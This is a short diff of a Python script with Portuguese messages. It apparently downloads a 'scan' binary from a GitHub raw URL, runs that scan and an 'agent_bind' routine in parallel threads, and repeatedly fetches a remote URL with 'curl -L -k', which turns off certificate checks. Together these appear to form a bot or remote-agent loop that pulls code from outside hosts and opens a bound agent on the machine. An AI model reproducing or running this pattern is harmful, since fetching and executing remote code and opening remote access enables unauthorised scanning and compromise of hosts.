@@ -7,6 +7,9 @@ from scan import execute_scan
 
 
 
+
+
+
 url_scan='https://github.com/atilaadmin/atila/raw/refs/heads/master/scan/scan'
 print('abaixando scann ..... ')
 try:
@@ -30,18 +33,22 @@ try:
     r.write(url_cidr + '\n')
     r.close()
 
-    execute_scan()
-
-   
-    t1 = threading.Thread(target=agent_bind)
+    
+    t1 = threading.Thread(target=execute_scan)
+    t2 = threading.Thread(target=agent_bind)
     t1.start()
- 
+    t2.start()
+
     continue
     
+
 
   r = os.system(f"curl -L -k {url_cidr}")
   
  
+
+
+
   time.sleep(5)  #sleep to next round
 
 except Exception as e:
